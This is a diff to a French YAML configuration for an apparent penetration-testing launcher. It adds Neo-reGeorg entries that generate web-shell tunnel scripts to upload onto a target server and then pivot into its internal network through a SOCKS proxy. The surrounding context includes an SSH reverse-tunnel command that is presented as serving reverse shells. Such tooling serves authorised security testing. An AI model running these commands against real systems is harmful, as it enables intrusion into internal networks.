@@ -27,6 +27,7 @@
 #   {burp_proxy}      proxy Burp (http://127.0.0.1:8080 par défaut)
 #   {chisel_port} {ligolo_port} {socks_port}  ports d'écoute côté attaquant (pivot)
 #   {pivot_subnet}    réseau interne à router à travers la cible (ex : 172.16.0.0/24)
+#   {tunnel_key}      clé partagée du tunnel HTTP reGeorg / Neo-reGeorg
 #   {wifi_iface} {mon_iface}  carte Wi-Fi et son interface en mode moniteur (wlan0, wlan0mon)
 #   {bssid} {channel} {essid}  réseau visé (choisi dans le tableau de l'onglet Wi-Fi, dans le scope Wi-Fi)
 #   {client}  MAC d'un appareil connecté (jamais broadcast)   {capture}  dernière capture .cap / .pcapng
@@ -110,6 +111,8 @@ defaults:
   ligolo_port: "11601"
   socks_port: "1080"
   pivot_subnet: 172.16.0.0/24
+  # reGeorg / Neo-reGeorg : clé partagée entre la génération et la connexion du tunnel HTTP
+  tunnel_key: ""
   # Wi-Fi : interface de la carte, interface en mode moniteur (créée par airmon-ng)
   wifi_iface: wlan0
   mon_iface: wlan0mon
@@ -2280,6 +2283,27 @@ tools:
     pty: true
     cmd: ssh -R {remote_port}:{back_to} -N -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null {user}@{target}
     help: "Ouvre un port sur la cible qui revient vers toi : pour une machine interne qui ne peut pas te joindre directement (reverse shell, téléchargement)."
+
+  - id: neoreg-generate
+    name: Générer les scripts de tunnel (Neo-reGeorg)
+    phase: access
+    rate: free
+    needs: neoreg
+    cmd: neoreg generate -k {tunnel_key} -o {peas_dir}/neoreg_servers
+    help: "Génère tunnel.jsp/.jspx/.aspx/.ashx/.php (clé {tunnel_key}) dans {peas_dir}/neoreg_servers, aussitôt servis par « Servir linpeas/winpeas ». Upload sur la cible celui qui correspond à son serveur web (webshell déjà là, upload non filtré, LFI vers RFI…), puis connecte-toi avec « reGeorg / Neo-reGeorg (SOCKS via HTTP) »."
+    highlight:
+      - 'Create neoreg server files'
+
+  - id: neoreg-connect
+    name: reGeorg / Neo-reGeorg (SOCKS via HTTP)
+    phase: pivot
+    needs: neoreg
+    pty: true
+    cmd: neoreg -k {tunnel_key} -u {url} -p {socks_port}
+    help: "Pivot par un simple accès web, sans shell interactif ni socket à ouvrir sur la cible (juste un fichier uploadé sur son serveur) : ouvre un proxy SOCKS5 sur 127.0.0.1:{socks_port} à mettre dans proxychains. {url} = l'adresse du script de tunnel uploadé (ex : http://cible/tunnel.php), {tunnel_key} = la clé choisie à la génération."
+    highlight:
+      - 'Starting socks server'
+      - 'error|Error|refused'
 
   # ── Post-exploitation ──────────────────────────────────────────────────────
   - id: serve-peas
